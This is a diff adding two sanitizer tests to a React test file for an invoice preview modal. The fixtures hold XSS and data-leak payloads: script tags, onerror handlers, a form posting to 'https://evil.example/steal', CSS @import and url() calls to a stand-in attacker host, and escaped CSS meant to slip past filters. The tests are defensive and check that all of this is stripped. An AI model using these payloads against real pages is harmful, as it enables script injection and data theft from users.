@@ -138,6 +138,65 @@ describe('InvoicePreviewModal', () => {
         expect(onDownload).toHaveBeenCalledTimes(1);
     });
 
+    it('sanitizes untrusted HTML, event handlers, forms, and external CSS imports before rendering preview HTML', () => {
+        render(
+            <InvoicePreviewModal
+                isOpen
+                onClose={vi.fn()}
+                title="Invoice Preview"
+                htmlContent={`
+                    <style>@import url(https://evil.example/a.css); .invoice-document { background: url(https://evil.example/leak); color: #111827; }</style>
+                    <div class="invoice-document">
+                        <base href="https://evil.example/" />
+                        <form action="https://evil.example/steal"><input name="secret" /></form>
+                        <iframe src="https://evil.example/frame"></iframe>
+                        <img src="x" onerror="window.__xss=true" />
+                        <script>window.__xssScript=true;</script>
+                        <p>Safe Content</p>
+                    </div>
+                `}
+            />
+        );
+
+        const previewPage = screen.getByTestId('invoice-preview-page');
+        expect(previewPage).toHaveTextContent('Safe Content');
+        expect(previewPage.querySelector('script')).toBeNull();
+        expect(previewPage.querySelector('iframe')).toBeNull();
+        expect(previewPage.querySelector('form')).toBeNull();
+        expect(previewPage.querySelector('base')).toBeNull();
+        const img = previewPage.querySelector('img');
+        expect(img?.getAttribute('onerror')).toBeNull();
+        const styleEl = previewPage.querySelector('style');
+        expect(styleEl).not.toBeNull();
+        expect(styleEl?.textContent || '').toContain('[data-testid="invoice-preview-page"]');
+        expect(styleEl?.textContent || '').not.toContain('@import');
+        expect(styleEl?.textContent || '').not.toContain('https://evil.example');
+    });
+
+    it('preserves leading invoice styles, scopes rules, neutralizes CSS escapes and fixed overlays (CRIT-09)', () => {
+        render(
+            <InvoicePreviewModal
+                isOpen
+                onClose={vi.fn()}
+                title="Invoice Preview"
+                htmlContent={`<style>.invoice-document { color: #111827; } body { display: none; } @\\69mport "https://evil.example/x.css"; .bg { background: u\\72l(https://evil.example/b); position: fixed; z-index: 999999; }</style><div class="invoice-document" style="position: fixed; background-image: u\\72l(https://evil.example/c);"><span>Styled</span></div>`}
+            />
+        );
+
+        const previewPage = screen.getByTestId('invoice-preview-page');
+        const styleEl = previewPage.querySelector('style');
+        expect(styleEl).not.toBeNull();
+        const cssText = styleEl?.textContent || '';
+        expect(cssText).toContain('[data-testid="invoice-preview-page"] .invoice-document');
+        expect(cssText).not.toMatch(/(^|[^a-zA-Z0-9_-])body\s*\{/);
+        expect(cssText).not.toContain('@import');
+        expect(cssText).not.toContain('https://evil.example');
+        expect(cssText).not.toContain('position: fixed');
+        const docEl = previewPage.querySelector('.invoice-document');
+        expect(docEl?.getAttribute('style') || '').not.toContain('position: fixed');
+        expect(docEl?.getAttribute('style') || '').not.toContain('https://evil.example');
+    });
+
     it('identifies canceled invoices as read-only historical records', () => {
         render(
             <InvoicePreviewModal
